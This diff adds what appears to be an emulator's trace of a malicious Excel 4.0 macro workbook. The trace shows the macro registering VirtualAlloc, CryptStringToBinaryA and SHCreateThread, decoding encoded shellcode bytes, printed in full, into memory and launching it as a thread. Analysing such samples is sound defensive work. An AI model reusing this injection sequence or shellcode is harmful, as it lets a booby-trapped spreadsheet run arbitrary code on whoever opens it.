@@ -1,0 +1,58 @@
+DOC:document                                     , Load              , opened Excel 97-2003 workbook (.xls); container: CFB compound file
+DOC:document                                     , Load              , XLM workbook loaded; entry point: Macro1!A1
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: Macro1!A1
+XLM:A1                                           , FullEvaluation    , GOTO(Macro1!A31)
+XLM:A31                                          , FullEvaluation    , A27()
+XLM:A27                                          , FullEvaluation    , SET.NAME(registerimports,A2)
+XLM:A28                                          , FullEvaluation    , SET.NAME(allocatememory,A6)
+XLM:A29                                          , FullEvaluation    , SET.NAME(writeloop,A13)
+XLM:A30                                          , FullEvaluation    , RETURN()
+XLM:A32                                          , FullEvaluation    , RegisterImports()
+XLM:A2                                           , HostAction        , REGISTER("kernel32","VirtualAlloc","JJJJJ","valloc",,1,9)
+XLM:A3                                           , HostAction        , REGISTER("crypt32","CryptStringToBinaryA","JCJJJNCC","cryptString",,1,9)
+XLM:A4                                           , HostAction        , REGISTER("shlwapi","SHCreateThread","JJCJJ","shCreateThread",,1,9)
+XLM:A5                                           , FullEvaluation    , RETURN()
+XLM:A33                                          , FullEvaluation    , AllocateMemory()
+XLM:A33                                          , FullEvaluation    , SET.NAME(targetaddress,AllocateMemory())
+XLM:A6                                           , FullEvaluation    , SET.NAME(curaddr,1342439424)
+XLM:A7                                           , FullEvaluation    , SET.NAME(targetaddr,0)
+XLM:A8                                           , FullEvaluation    , WHILE(targetAddr=0) -> [true]
+XLM:A9                                           , FullEvaluation    , 	SET.NAME(targetaddr,1342439424)
+XLM:A10                                          , FullEvaluation    , 	SET.NAME(curaddr,1342701568)
+XLM:A11                                          , FullEvaluation    , NEXT
+XLM:A8                                           , FullEvaluation    , WHILE(targetAddr=0) -> [false]
+XLM:A12                                          , FullEvaluation    , 1342439424
+XLM:A34                                          , Branching         , IF(ISNUMBER(SEARCH("32",GET.WORKSPACE(1))),SET.NAME("payload",B1),SET.NAME("payload",C1))
+XLM:A34                                          , FullEvaluation    , [TRUE] SET.NAME(payload,B1)
+XLM:A35                                          , FullEvaluation    , WriteLoop(targetAddress,payload,"")
+XLM:A35                                          , FullEvaluation    , SET.NAME(byteswritten,WriteLoop(targetAddress,payload,""))
+XLM:A13                                          , FullEvaluation    , ARGUMENT(targetwriteaddr,1342439424)
+XLM:A14                                          , FullEvaluation    , ARGUMENT(curwriteref,B1)
+XLM:A15                                          , FullEvaluation    , ARGUMENT(decryptkey,)
+XLM:A16                                          , FullEvaluation    , SET.NAME(curloopwriteaddr,1342439424)
+XLM:A17                                          , FullEvaluation    , WHILE(curWriteRef<>"END") -> [true]
+XLM:A18                                          , FullEvaluation    , 	IF(LEN(decryptKey)>0) -> [false]
+XLM:A21                                          , FullEvaluation    , 	cryptString(BYTES[189](89 E6 DD C2 D9 76 F4 5B 53 59 49 49 49 49 49 49 49 49 49 49 43 43 43 43 43 43 37 51 5A 6A 41 58 50 30 41 30 41 6B 41 41 51 32 41 42 32 42 42 30 42 42 41 42 58 50 38 41 42 75 4A 49 69 6C 7A 48 4E 62 53 30 67 70 45 50 51 70 4C 49 58 65 35 61 59 50 32 44 4C 4B 32 70 50 30 6E 6B 43 62 66 6C 4E 6B 62 72 64 54 6E 6B 34 32 37 58 34 4F 78 37 32 6A 34 66 65 61 69 6F 6E 4C 45 6C 63 51 43 4C 54 42 56 4C 31 30 39 51 58 4F 76 6D 45 51 4F 37 6A 42 79 62 73 62 70 57 4C 4B 56 32 46 70 6C 4B 31 5A 37 4C 4C 4B 70 4C 52 31 72 58 69 73 73 78 45 51 48 51 56 31 6C 4B 53 69 67 50 37),252,1,1342439424,256,"","")
+XLM:A22                                          , FullEvaluation    , 	END.IF
+XLM:A23                                          , FullEvaluation    , 	SET.NAME(curloopwriteaddr,1342439613)
+XLM:A24                                          , FullEvaluation    , 	SET.NAME(curwriteref,B2)
+XLM:A25                                          , FullEvaluation    , NEXT
+XLM:A17                                          , FullEvaluation    , WHILE(curWriteRef<>"END") -> [true]
+XLM:A18                                          , FullEvaluation    , 	IF(LEN(decryptKey)>0) -> [false]
+XLM:A21                                          , FullEvaluation    , 	cryptString(BYTES[189](71 4A 73 6C 4B 30 49 65 48 6A 43 47 4A 73 79 4E 6B 70 34 6E 6B 57 71 69 46 35 61 6B 4F 4E 4C 4B 71 6A 6F 76 6D 55 51 4B 77 65 68 4B 50 72 55 39 66 53 33 63 4D 48 78 47 4B 31 6D 45 74 31 65 6D 34 33 68 6E 6B 53 68 76 44 55 51 39 43 33 56 6C 4B 34 4C 32 6B 4C 4B 71 48 75 4C 45 51 7A 73 4E 6B 76 64 6E 6B 67 71 78 50 6E 69 32 64 57 54 47 54 53 6B 73 6B 63 51 71 49 62 7A 76 31 59 6F 6D 30 53 6F 51 4F 30 5A 4E 6B 65 42 6A 4B 6E 6D 63 6D 42 4A 55 51 6E 6D 4F 75 4F 42 45 50 37 70 77 70 42 70 70 68 35 61 4E 6B 42 4F 4F 77 69 6F 4A 75 6F 4B 79 70 45 4D 54 6A 56 6A 63 58),252,1,1342439613,256,"","")
+XLM:A22                                          , FullEvaluation    , 	END.IF
+XLM:A23                                          , FullEvaluation    , 	SET.NAME(curloopwriteaddr,1342439802)
+XLM:A24                                          , FullEvaluation    , 	SET.NAME(curwriteref,B3)
+XLM:A25                                          , FullEvaluation    , NEXT
+XLM:A17                                          , FullEvaluation    , WHILE(curWriteRef<>"END") -> [true]
+XLM:A18                                          , FullEvaluation    , 	IF(LEN(decryptKey)>0) -> [false]
+XLM:A21                                          , FullEvaluation    , 	cryptString(BYTES[70](39 36 5A 35 4F 4D 6F 6D 69 6F 79 45 55 6C 57 76 53 4C 75 5A 6D 50 79 6B 49 70 73 45 55 55 6D 6B 53 77 45 43 71 62 62 4F 63 5A 45 50 30 53 6B 4F 79 45 63 53 35 31 70 6C 43 53 46 4E 73 55 53 48 45 35 43 30 41 41),96,1,1342439802,256,"","")
+XLM:A22                                          , FullEvaluation    , 	END.IF
+XLM:A23                                          , FullEvaluation    , 	SET.NAME(curloopwriteaddr,1342439874)
+XLM:A24                                          , FullEvaluation    , 	SET.NAME(curwriteref,B4)
+XLM:A25                                          , FullEvaluation    , NEXT
+XLM:A17                                          , FullEvaluation    , WHILE(curWriteRef<>"END") -> [false]
+XLM:A26                                          , FullEvaluation    , 450
+XLM:A36                                          , HostAction        , CALL("Xlcall32","Excel4","2JRJRRRRRRR#",150,,7,"shlwapi","SHCreateThread","JJCJJ",1342439424,"",0,0)
+WINRT                                            , CallDLL           , xlcall32.Excel4(150,,7,"shlwapi","SHCreateThread","JJCJJ",1342439424,"",0,0) -> 0 [PartialEvaluation]
+XLM:A37                                          , End               , HALT()
